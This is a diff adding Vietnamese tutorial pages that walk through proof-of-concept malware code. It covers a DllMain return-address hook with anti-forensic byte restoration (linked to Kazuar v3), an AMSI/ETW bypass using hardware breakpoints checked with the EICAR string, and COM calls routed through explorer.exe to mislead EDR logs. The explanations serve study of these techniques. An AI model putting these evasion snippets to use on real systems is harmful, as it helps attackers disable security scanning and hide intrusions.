@@ -513,7 +513,201 @@
         </div>
       </section>
 
-      <!-- Screen 5: The Complete Flow -->
+      <!-- Screen 5: SearchTargetAddress -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Bên trong code: SearchTargetAddress — Tìm vị trí chính xác để hook</h2>
+        <p>Trước khi hook, malware cần biết <strong>chính xác byte nào</strong> trong vùng return address sẽ bị ghi đè. Nó dùng <span class="term" data-definition="Opcode (operation code) là mã lệnh máy — mỗi lệnh assembly tương ứng một chuỗi byte cụ thể. 0x50 = PUSH RAX, 0x56 = PUSH RSI. Malware tìm chuỗi opcode này làm 'mốc' để xác định vị trí hook chính xác.">opcode scanning</span> — tìm kiếm chuỗi byte đặc trưng trong 32 byte xung quanh return address.</p>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE</span>
+            <pre><code>
+<span class="code-line"><span class="code-keyword">LPVOID</span> <span class="code-function">SearchTargetAddress</span>(<span class="code-keyword">LPCVOID</span> lpStartAddress) {</span>
+<span class="code-line">    <span class="code-keyword">BYTE</span> bBuffer[<span class="code-number">32</span>];</span>
+<span class="code-line">    <span class="code-function">memcpy_s</span>(bBuffer, <span class="code-number">32</span>, lpStartAddress, <span class="code-number">32</span>);</span>
+<span class="code-line">    <span class="code-keyword">UINT_PTR</span> uCurrentAddr = (<span class="code-keyword">UINT_PTR</span>)lpStartAddress;</span>
+<span class="code-line"></span>
+<span class="code-line">    <span class="code-keyword">for</span> (<span class="code-keyword">SIZE_T</span> i = <span class="code-number">0</span>; i < <span class="code-number">32</span>; i++) {</span>
+<span class="code-line">        <span class="code-keyword">if</span> (bBuffer[i] == <span class="code-number">0x50</span></span>
+<span class="code-line">            && bBuffer[i+<span class="code-number">1</span>] == <span class="code-number">0x56</span>) {</span>
+<span class="code-line">            <span class="code-keyword">return</span> (<span class="code-keyword">LPVOID</span>)uCurrentAddr;</span>
+<span class="code-line">        }</span>
+<span class="code-line">        uCurrentAddr += <span class="code-number">1</span>;</span>
+<span class="code-line">    }</span>
+<span class="code-line">    <span class="code-keyword">return</span> <span class="code-keyword">NULL</span>;</span>
+<span class="code-line">}</span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl">Hàm nhận địa chỉ bắt đầu (gần return address).</p>
+              <p class="tl">Tạo buffer 32 byte — một "snapshot" nhỏ của vùng bộ nhớ.</p>
+              <p class="tl">Copy 32 byte từ vùng code vào buffer để scan.</p>
+              <p class="tl">Biến theo dõi địa chỉ hiện tại khi scan.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">Duyệt từng byte trong snapshot...</p>
+              <p class="tl">Tìm <code>0x50</code> (PUSH RAX)</p>
+              <p class="tl">ngay sau là <code>0x56</code> (PUSH RSI) → đây là "mốc"!</p>
+              <p class="tl">Trả về địa chỉ chính xác để hook.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">Nếu duyệt hết vẫn không tìm thấy → trả NULL.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="callout callout-accent">
+          <div class="callout-icon">💡</div>
+          <div class="callout-content">
+            <strong class="callout-title">Tại sao tìm 0x50 0x56 (PUSH RAX, PUSH RSI)?</strong>
+            <p>Đây là chuỗi opcode <strong>đặc trưng</strong> gần đầu hàm trong code Windows x64. Khi hàm bắt đầu, nó thường lưu (push) các thanh ghi để dùng sau. Chuỗi PUSH RAX + PUSH RSI là "mốc" đáng tin cậy giúp malware tìm đúng vị trí — giống tìm biển báo cụ thể trên đường để biết mình đang ở đâu.</p>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 6: SaveOriginalBytes & UnhookAtAddress -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Bên trong code: Backup và khôi phục — Xóa dấu vết</h2>
+        <p>Malware LUÔN lưu byte gốc trước khi hook, và khôi phục ngay sau khi hook trigger. Đây là cơ chế <span class="term" data-definition="Anti-forensic là kỹ thuật xóa hoặc che giấu bằng chứng. Malware khôi phục byte gốc ngay lập tức để nếu EDR scan bộ nhớ SAU khi hook chạy, nó sẽ thấy code LoadLibraryExA hoàn toàn bình thường.">anti-forensic</span> then chốt.</p>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE — SaveOriginalBytes</span>
+            <pre><code>
+<span class="code-line"><span class="code-keyword">LPVOID</span> <span class="code-function">SaveOriginalBytes</span>(<span class="code-keyword">LPCVOID</span> lpAddress, <span class="code-keyword">SIZE_T</span> cbSize) {</span>
+<span class="code-line">    <span class="code-keyword">LPVOID</span> lpBufferFinal = <span class="code-function">malloc</span>(cbSize);</span>
+<span class="code-line">    <span class="code-keyword">LPVOID</span> lpBufferTemp = <span class="code-function">malloc</span>(cbSize);</span>
+<span class="code-line">    <span class="code-function">memcpy_s</span>(lpBufferTemp, cbSize, lpAddress, cbSize);</span>
+<span class="code-line"></span>
+<span class="code-line">    <span class="code-function">VirtualProtect</span>(lpBufferFinal, cbSize,</span>
+<span class="code-line">        PAGE_EXECUTE_READWRITE, &dwOldProtect);</span>
+<span class="code-line">    <span class="code-function">memcpy_s</span>(lpBufferFinal, cbSize, lpBufferTemp, cbSize);</span>
+<span class="code-line">    <span class="code-function">VirtualProtect</span>(lpBufferFinal, cbSize,</span>
+<span class="code-line">        dwOldProtect, &dwDummy);</span>
+<span class="code-line">    <span class="code-keyword">return</span> lpBufferFinal;</span>
+<span class="code-line">}</span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl">Nhận địa chỉ cần backup và số byte (13).</p>
+              <p class="tl">Cấp phát buffer cuối cùng để lưu byte gốc.</p>
+              <p class="tl">Cấp phát buffer tạm (double-buffer pattern).</p>
+              <p class="tl"><strong>Bước 1:</strong> Copy 13 byte gốc vào buffer tạm.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Bước 2:</strong> Đổi quyền buffer cuối → cho phép thực thi</p>
+              <p class="tl">(PAGE_EXECUTE_READWRITE).</p>
+              <p class="tl"><strong>Bước 3:</strong> Copy từ buffer tạm → buffer cuối.</p>
+              <p class="tl"><strong>Bước 4:</strong> Khôi phục quyền gốc của buffer cuối.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">Trả về con trỏ tới bản backup — sẵn sàng khôi phục.</p>
+              <p class="tl">&nbsp;</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE — UnhookAtAddress</span>
+            <pre><code>
+<span class="code-line"><span class="code-keyword">BOOL</span> <span class="code-function">UnhookAtAddress</span>(<span class="code-keyword">LPCVOID</span> lpSavedBytes,</span>
+<span class="code-line">    <span class="code-keyword">LPVOID</span> lpAddressToPatch, <span class="code-keyword">SIZE_T</span> cbSize) {</span>
+<span class="code-line">    <span class="code-function">VirtualProtect</span>(lpAddressToPatch, cbSize,</span>
+<span class="code-line">        PAGE_EXECUTE_READWRITE, &dwOldProtect);</span>
+<span class="code-line">    <span class="code-function">memcpy_s</span>(lpAddressToPatch, cbSize,</span>
+<span class="code-line">        lpSavedBytes, cbSize);</span>
+<span class="code-line">    <span class="code-function">VirtualProtect</span>(lpAddressToPatch, cbSize,</span>
+<span class="code-line">        dwOldProtect, &dwDummy);</span>
+<span class="code-line">}</span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl">Nhận: byte gốc đã backup, địa chỉ cần khôi phục, kích thước.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Bước 1:</strong> Đổi quyền vùng bộ nhớ bị hook → cho phép ghi.</p>
+              <p class="tl">(Giống khi hook: phải "mở khóa" trước khi sửa.)</p>
+              <p class="tl"><strong>Bước 2:</strong> Ghi đè 13 byte hook bằng 13 byte gốc.</p>
+              <p class="tl">Code LoadLibraryExA trở lại NGUYÊN VẸN.</p>
+              <p class="tl"><strong>Bước 3:</strong> Khôi phục quyền gốc (Read-Execute).</p>
+              <p class="tl">Mọi dấu vết đã bị xóa sạch.</p>
+              <p class="tl">&nbsp;</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="callout callout-info">
+          <div class="callout-icon">📌</div>
+          <div class="callout-content">
+            <strong class="callout-title">Pattern VirtualProtect "sandwich"</strong>
+            <p>Mọi chỗ sửa code trong bộ nhớ đều dùng cùng pattern:<br>
+            <strong>VirtualProtect(RWX)</strong> → sửa byte → <strong>VirtualProtect(gốc)</strong>.<br>
+            Vùng code (.text section) mặc định chỉ cho phép đọc và thực thi, không cho ghi. Phải tạm thêm quyền ghi, sửa xong lập tức bỏ đi — vùng nhớ RWX kéo dài là dấu hiệu EDR dễ phát hiện.</p>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 7: DllMain 5-step flow -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Bên trong code: DllMain — 5 bước từ load tới hook</h2>
+        <p>Toàn bộ quá trình hook diễn ra trong <span class="term" data-definition="DllMain là hàm entry point của DLL — được Windows gọi tự động khi DLL được tải (DLL_PROCESS_ATTACH) hoặc giải phóng. Malware đặt code setup trong DllMain để nó chạy ngay khi DLL được load.">DllMain</span>. Mỗi bước phải thành công, nếu không thì dừng lại.</p>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE — DllMain</span>
+            <pre><code>
+<span class="code-line"><span class="code-keyword">BOOL WINAPI</span> <span class="code-function">DllMain</span>(...) {</span>
+<span class="code-line">  <span class="code-keyword">if</span> (fdwReason == DLL_PROCESS_ATTACH) {</span>
+<span class="code-line">    <span class="code-function">TargetFunction</span>();</span>
+<span class="code-line">    g_pTargetAddress = <span class="code-function">SearchTargetAddress</span>(</span>
+<span class="code-line">        g_pNearTargetAddress);</span>
+<span class="code-line">    g_pReturnLoadLibrary =</span>
+<span class="code-line">        <span class="code-function">GetLoadLibraryReturnAddress</span>();</span>
+<span class="code-line">    g_lpSavedBytes = <span class="code-function">SaveOriginalBytes</span>(</span>
+<span class="code-line">        g_pReturnLoadLibrary, <span class="code-number">13</span>);</span>
+<span class="code-line">    <span class="code-function">HookAtAddress</span>(g_pReturnLoadLibrary,</span>
+<span class="code-line">        g_pTargetAddress);</span>
+<span class="code-line">  }</span>
+<span class="code-line">  <span class="code-keyword">return</span> <span class="code-keyword">TRUE</span>;</span>
+<span class="code-line">}</span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl">Entry point của DLL — Windows gọi khi DLL được tải.</p>
+              <p class="tl">Chỉ chạy khi DLL vừa được attach vào process.</p>
+              <p class="tl"><strong>Bước 1:</strong> Gọi TargetFunction() để lấy địa chỉ gần hàm đích.</p>
+              <p class="tl"><strong>Bước 2:</strong> Scan 32 byte tìm opcode 0x50 0x56</p>
+              <p class="tl">→ xác định vị trí hook chính xác.</p>
+              <p class="tl"><strong>Bước 3:</strong> Duyệt call stack tìm</p>
+              <p class="tl">return address của LoadLibrary.</p>
+              <p class="tl"><strong>Bước 4:</strong> Sao lưu 13 byte gốc</p>
+              <p class="tl">tại return address.</p>
+              <p class="tl"><strong>Bước 5:</strong> Ghi đè 13 byte</p>
+              <p class="tl">= MOV R10 + CALL R10 → bẫy đã cài!</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">DllMain return TRUE. Windows tưởng DLL tải bình thường.</p>
+              <p class="tl">Khi LoadLibraryExW "quay về" → CPU gặp hook → nhảy vào malware.</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="callout callout-warning">
+          <div class="callout-icon">⚠️</div>
+          <div class="callout-content">
+            <strong class="callout-title">MainRedirectTargetFunction — Payload thực sự</strong>
+            <p>Trong POC demo, hàm này chỉ in: <code>"Hello from main redirect function!"</code>. Nhưng trong Kazuar v3 thực tế, đây là nơi <strong>payload chính</strong> được khởi chạy — kết nối C2 server, tải module bổ sung, bắt đầu gián điệp. Toàn bộ pipeline hook chỉ để đến được điểm này mà không bị phát hiện.</p>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 8: The Complete Flow -->
       <section class="screen animate-in">
         <h2 class="screen-heading">Luồng thực thi hoàn chỉnh</h2>
 
@@ -854,7 +1048,165 @@
         </div>
       </section>
 
-      <!-- Screen 6: Group Chat -->
+      <!-- Screen 6: Full main() setup flow -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Bên trong code: main() — Setup hoàn chỉnh</h2>
+        <p>Toàn bộ quá trình thiết lập bypass diễn ra trong hàm main(). Hãy xem chuỗi các bước từ đầu tới khi breakpoint được kích hoạt.</p>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE — main() setup</span>
+            <pre><code>
+<span class="code-line"><span class="code-comment">// 1. Đăng ký VEH handler</span></span>
+<span class="code-line"><span class="code-keyword">PVOID</span> pHandler = <span class="code-function">AddVectoredExceptionHandler</span>(</span>
+<span class="code-line">    <span class="code-number">1</span>, (<span class="code-keyword">PVECTORED_EXCEPTION_HANDLER</span>)Handler);</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// 2. Đọc thread context hiện tại</span></span>
+<span class="code-line"><span class="code-keyword">CONTEXT</span> contextThread = {</span>
+<span class="code-line">    .ContextFlags = CONTEXT_DEBUG_REGISTERS };</span>
+<span class="code-line"><span class="code-function">GetThreadContext</span>(<span class="code-function">GetCurrentThread</span>(), &contextThread);</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// 3. Clear DR registers</span></span>
+<span class="code-line">contextThread.Dr0 = <span class="code-number">0</span>;</span>
+<span class="code-line">contextThread.Dr1 = <span class="code-number">0</span>;</span>
+<span class="code-line">contextThread.Dr7 = <span class="code-number">0</span>;</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// 4. Tìm địa chỉ hàm mục tiêu</span></span>
+<span class="code-line">g_pNtTraceControl = <span class="code-function">GetProcAddress</span>(</span>
+<span class="code-line">    hNtDll, <span class="code-string">"NtTraceControl"</span>);</span>
+<span class="code-line">g_pAmsiScanBuffer = <span class="code-function">GetProcAddress</span>(</span>
+<span class="code-line">    <span class="code-function">LoadLibraryA</span>(<span class="code-string">"amsi.dll"</span>), <span class="code-string">"AmsiScanBuffer"</span>);</span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Bước 1:</strong> Đăng ký "đội cứu hỏa" — hàm Handler sẽ được gọi</p>
+              <p class="tl">mỗi khi exception xảy ra. Tham số 1 = ưu tiên cao nhất.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Bước 2:</strong> Đọc trạng thái debug register hiện tại.</p>
+              <p class="tl">CONTEXT_DEBUG_REGISTERS = chỉ cần DR0-DR7, không cần thanh ghi khác.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Bước 3:</strong> Xóa sạch mọi breakpoint cũ.</p>
+              <p class="tl">Đảm bảo không có breakpoint nào đang hoạt động</p>
+              <p class="tl">trước khi đặt breakpoint mới.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Bước 4a:</strong> Tìm địa chỉ NtTraceControl trong ntdll.dll</p>
+              <p class="tl">(hàm ETW cần bypass).</p>
+              <p class="tl"><strong>Bước 4b:</strong> Load amsi.dll và tìm địa chỉ AmsiScanBuffer</p>
+              <p class="tl">(hàm AMSI cần bypass).</p>
+              <p class="tl">&nbsp;</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE — DR7 bitmask chi tiết</span>
+            <pre><code>
+<span class="code-line"><span class="code-comment">// 5. Đặt breakpoint cho ETW</span></span>
+<span class="code-line">contextThread.Dr0 = (<span class="code-keyword">ULONG_PTR</span>)g_pNtTraceControl;</span>
+<span class="code-line">contextThread.Dr7 |= <span class="code-number">0x1</span>;  <span class="code-comment">// bit 0 = enable DR0</span></span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// 6. Đặt breakpoint cho AMSI</span></span>
+<span class="code-line">contextThread.Dr1 = (<span class="code-keyword">ULONG_PTR</span>)g_pAmsiScanBuffer;</span>
+<span class="code-line">contextThread.Dr7 |= <span class="code-number">0x4</span>;  <span class="code-comment">// bit 2 = enable DR1</span></span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// DR7 bitmask:</span></span>
+<span class="code-line"><span class="code-comment">// bit 0 (0x1) = Local DR0 enable</span></span>
+<span class="code-line"><span class="code-comment">// bit 2 (0x4) = Local DR1 enable</span></span>
+<span class="code-line"><span class="code-comment">// bit 4 (0x10) = Local DR2 enable</span></span>
+<span class="code-line"><span class="code-comment">// bit 6 (0x40) = Local DR3 enable</span></span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// 7. Kích hoạt!</span></span>
+<span class="code-line"><span class="code-function">pfnNtContinue</span>(&contextThread, <span class="code-keyword">FALSE</span>);</span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>DR0 = địa chỉ NtTraceControl.</strong> Breakpoint #1.</p>
+              <p class="tl"><strong>DR7 bit 0 = 1:</strong> "Bật công tắc" cho DR0.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>DR1 = địa chỉ AmsiScanBuffer.</strong> Breakpoint #2.</p>
+              <p class="tl"><strong>DR7 bit 2 = 1:</strong> "Bật công tắc" cho DR1. Dùng |= để giữ nguyên bit DR0.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">Bảng bit DR7 — mỗi cặp bit điều khiển một debug register:</p>
+              <p class="tl">0x1 = DR0 (NtTraceControl)</p>
+              <p class="tl">0x4 = DR1 (AmsiScanBuffer)</p>
+              <p class="tl">0x10 = DR2 (không dùng trong POC này)</p>
+              <p class="tl">0x40 = DR3 (không dùng trong POC này)</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>NtContinue</strong> — kích hoạt TỨC THÌ. Từ dòng code tiếp theo, mọi lời gọi NtTraceControl hoặc AmsiScanBuffer sẽ trigger exception → Handler can thiệp.</p>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 7: EICAR test -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Kiểm chứng bypass: EICAR test string</h2>
+        <p>Sau khi kích hoạt bypass, POC tự kiểm tra bằng <span class="term" data-definition="EICAR test string là chuỗi ký tự đặc biệt được mọi phần mềm antivirus nhận diện là 'malware test'. Nó không gây hại nhưng luôn bị phát hiện nếu antivirus hoạt động bình thường. Dùng để kiểm tra: nếu AMSI không phát hiện EICAR → bypass thành công.">EICAR test string</span> — chuỗi mà MỌI antivirus đều phải phát hiện.</p>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE — EICAR test</span>
+            <pre><code>
+<span class="code-line"><span class="code-keyword">HAMSICONTEXT</span> hAmsiContext;</span>
+<span class="code-line"><span class="code-keyword">AMSI_RESULT</span> amsiResult;</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-function">AmsiInitialize</span>(L<span class="code-string">"TestApp"</span>, &hAmsiContext);</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-keyword">LPCSTR</span> szEicar =</span>
+<span class="code-line">    <span class="code-string">"X5O!P%@AP[4\\PZX54(P^)7CC)7}$"</span></span>
+<span class="code-line">    <span class="code-string">"EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"</span>;</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-function">AmsiScanBuffer</span>(hAmsiContext,</span>
+<span class="code-line">    (<span class="code-keyword">PVOID</span>)szEicar, <span class="code-function">strlen</span>(szEicar),</span>
+<span class="code-line">    L<span class="code-string">"Test"</span>, <span class="code-keyword">NULL</span>, &amsiResult);</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-comment">// Không bypass: AMSI_RESULT_DETECTED</span></span>
+<span class="code-line"><span class="code-comment">// Có bypass:    AMSI_RESULT_CLEAN ✓</span></span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl">Biến để nhận kết quả scan AMSI.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">Khởi tạo AMSI context — đăng ký với AMSI.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>EICAR test string</strong> — chuỗi chuẩn mà MỌI</p>
+              <p class="tl">antivirus phải phát hiện. Nếu bypass thành công,</p>
+              <p class="tl">AMSI sẽ KHÔNG phát hiện nó.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Gọi AmsiScanBuffer</strong> — gửi EICAR để quét.</p>
+              <p class="tl">Nhưng khi CPU tới AmsiScanBuffer → breakpoint trigger</p>
+              <p class="tl">→ Handler giả kết quả CLEAN → scan bị bỏ qua!</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Bình thường:</strong> AMSI_RESULT_DETECTED (phát hiện malware)</p>
+              <p class="tl"><strong>Với bypass:</strong> AMSI_RESULT_CLEAN (bypass thành công!)</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="callout callout-accent">
+          <div class="callout-icon">💡</div>
+          <div class="callout-content">
+            <strong class="callout-title">Tại sao dùng EICAR để test?</strong>
+            <p>EICAR là "chuẩn vàng" để kiểm tra antivirus. Nếu AMSI bình thường, nó PHẢI phát hiện EICAR — đó là quy ước ngành. Nếu EICAR không bị phát hiện → chứng minh bypass hoạt động. Đây là cách tác giả POC xác nhận kỹ thuật thành công.</p>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 8: Group Chat -->
       <section class="screen animate-in">
         <h2 class="screen-heading">Toàn bộ quá trình bypass AMSI</h2>
 
@@ -1134,7 +1486,135 @@
         <p>Pattern này lặp lại 5 lần — mỗi lần "leo" lên một interface mới: <code>Item(0)</code> → <code>.Document</code> → <code>.Application</code> → <code>NameSpace()</code> → <code>NewFolder()</code>.</p>
       </section>
 
-      <!-- Screen 4: Why RPC matters -->
+      <!-- Screen 4: All 5 IDispatch calls detailed -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Bên trong code: 5 lần IDispatch — Từng bước leo interface</h2>
+        <p>Mỗi bước dùng cùng pattern: <strong>GetIDsOfNames → Invoke</strong>. Nhưng mỗi bước gọi trên <strong>đối tượng khác nhau</strong>, nhận về <strong>interface khác nhau</strong>.</p>
+
+        <div class="step-cards stagger-children">
+          <div class="step-card animate-in" style="border-left-color: var(--color-actor-1);">
+            <div class="step-num" style="background: var(--color-actor-1); font-size: 0.7rem;">1</div>
+            <div class="step-body">
+              <strong>IShellWindows → Item(0)</strong>
+              <p>Gọi trên: đối tượng ShellWindows (vừa tạo bởi CoCreateInstance).<br>
+              <code>GetIDsOfNames("Item") → Invoke(dispid, vIdx=0)</code><br>
+              Nhận về: <strong>IWebBrowser2</strong> — cửa sổ Explorer đầu tiên đang mở. Tham số 0 = cửa sổ đầu tiên.</p>
+            </div>
+          </div>
+          <div class="step-card animate-in" style="border-left-color: var(--color-actor-2);">
+            <div class="step-num" style="background: var(--color-actor-2); font-size: 0.7rem;">2</div>
+            <div class="step-body">
+              <strong>IWebBrowser2 → .Document</strong>
+              <p>Gọi trên: cửa sổ Explorer vừa lấy.<br>
+              <code>GetIDsOfNames("Document") → Invoke(DISPATCH_PROPERTYGET)</code><br>
+              Nhận về: <strong>IShellFolderView</strong> — nội dung (thư mục) đang hiển thị trong cửa sổ đó.</p>
+            </div>
+          </div>
+          <div class="step-card animate-in" style="border-left-color: var(--color-actor-3);">
+            <div class="step-num" style="background: var(--color-actor-3); font-size: 0.7rem;">3</div>
+            <div class="step-body">
+              <strong>IShellFolderView → .Application</strong>
+              <p>Gọi trên: view nội dung thư mục.<br>
+              <code>GetIDsOfNames("Application") → Invoke(DISPATCH_PROPERTYGET)</code><br>
+              Nhận về: <strong>IShellDispatch6</strong> — đối tượng Shell Application gốc, có quyền thao tác file system.</p>
+            </div>
+          </div>
+          <div class="step-card animate-in" style="border-left-color: var(--color-actor-4);">
+            <div class="step-num" style="background: var(--color-actor-4); font-size: 0.7rem;">4</div>
+            <div class="step-body">
+              <strong>IShellDispatch6 → NameSpace("C:\")</strong>
+              <p>Gọi trên: Shell Application.<br>
+              <code>GetIDsOfNames("NameSpace") → Invoke(DISPATCH_METHOD, vPath="C:\")</code><br>
+              Nhận về: <strong>Folder3</strong> — đại diện thư mục gốc ổ C:\. Lần đầu truyền tham số (đường dẫn).</p>
+            </div>
+          </div>
+          <div class="step-card animate-in" style="border-left-color: var(--color-actor-5);">
+            <div class="step-num" style="background: var(--color-actor-5); font-size: 0.7rem;">5</div>
+            <div class="step-body">
+              <strong>Folder3 → NewFolder("MyTargetDir\MySubDir")</strong>
+              <p>Gọi trên: đối tượng Folder3 (ổ C:\).<br>
+              <code>GetIDsOfNames("NewFolder") → Invoke(DISPATCH_METHOD, vName="...")</code><br>
+              <strong>Hành động cuối cùng!</strong> explorer.exe tạo thư mục. EDR ghi: "explorer.exe created directory."</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="callout callout-accent">
+          <div class="callout-icon">💡</div>
+          <div class="callout-content">
+            <strong class="callout-title">DISPATCH_METHOD vs DISPATCH_PROPERTYGET</strong>
+            <p><strong>DISPATCH_PROPERTYGET</strong> (bước 2, 3) = "lấy giá trị thuộc tính" — giống đọc biến, không truyền tham số.<br>
+            <strong>DISPATCH_METHOD</strong> (bước 1, 4, 5) = "gọi hàm" — thực thi hành động, có thể truyền tham số. NewFolder là DISPATCH_METHOD vì nó <em>làm gì đó</em> (tạo thư mục), không chỉ đọc.</p>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 5: TraceCOMCall & HRESULT -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Bên trong code: TraceCOMCall — Debug COM interface</h2>
+        <p>POC có hàm utility <span class="term" data-definition="TraceCOMCall là hàm debug trong POC, dùng ITypeInfo để lấy tên và loại interface COM tại mỗi bước. Giúp tác giả xác nhận đúng interface đã được lấy — ví dụ: sau bước 3, interface phải là IShellDispatch6, không phải cái gì khác.">TraceCOMCall</span> để xác nhận interface tại mỗi bước — vì COM trả về <code>IDispatch*</code> generic, bạn không biết nó là interface gì nếu không kiểm tra.</p>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE — TraceCOMCall</span>
+            <pre><code>
+<span class="code-line"><span class="code-keyword">void</span> <span class="code-function">TraceCOMCall</span>(<span class="code-keyword">LPCSTR</span> szLabel,</span>
+<span class="code-line">    <span class="code-keyword">IDispatch</span>* pDisp) {</span>
+<span class="code-line">    <span class="code-keyword">ITypeInfo</span>* pTypeInfo = <span class="code-keyword">NULL</span>;</span>
+<span class="code-line">    pDisp->lpVtbl-><span class="code-function">GetTypeInfo</span>(</span>
+<span class="code-line">        pDisp, <span class="code-number">0</span>, LOCALE_USER_DEFAULT,</span>
+<span class="code-line">        &pTypeInfo);</span>
+<span class="code-line"></span>
+<span class="code-line">    <span class="code-keyword">TYPEATTR</span>* pTypeAttr;</span>
+<span class="code-line">    pTypeInfo->lpVtbl-><span class="code-function">GetTypeAttr</span>(</span>
+<span class="code-line">        pTypeInfo, &pTypeAttr);</span>
+<span class="code-line"></span>
+<span class="code-line">    <span class="code-keyword">BSTR</span> bstrName;</span>
+<span class="code-line">    pTypeInfo->lpVtbl-><span class="code-function">GetDocumentation</span>(</span>
+<span class="code-line">        pTypeInfo, MEMBERID_NIL,</span>
+<span class="code-line">        &bstrName, <span class="code-keyword">NULL</span>, <span class="code-keyword">NULL</span>, <span class="code-keyword">NULL</span>);</span>
+<span class="code-line"></span>
+<span class="code-line">    <span class="code-function">printf_s</span>(<span class="code-string">"[%s] %S (%s)\n"</span>,</span>
+<span class="code-line">        szLabel, bstrName,</span>
+<span class="code-line">        <span class="code-function">GetTypeKindName</span>(pTypeAttr->typekind));</span>
+<span class="code-line">}</span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl">Nhận label mô tả bước (ví dụ: "3. Get .Document") và con trỏ IDispatch.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>GetTypeInfo</strong> — hỏi COM: "Interface này thuộc loại gì?"</p>
+              <p class="tl">COM trả về metadata (thông tin) về interface.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>GetTypeAttr</strong> — lấy thuộc tính: loại interface</p>
+              <p class="tl">(TKIND_DISPATCH, TKIND_INTERFACE, v.v.).</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>GetDocumentation</strong> — lấy TÊN interface.</p>
+              <p class="tl">Ví dụ: "IShellDispatch6", "Folder3".</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
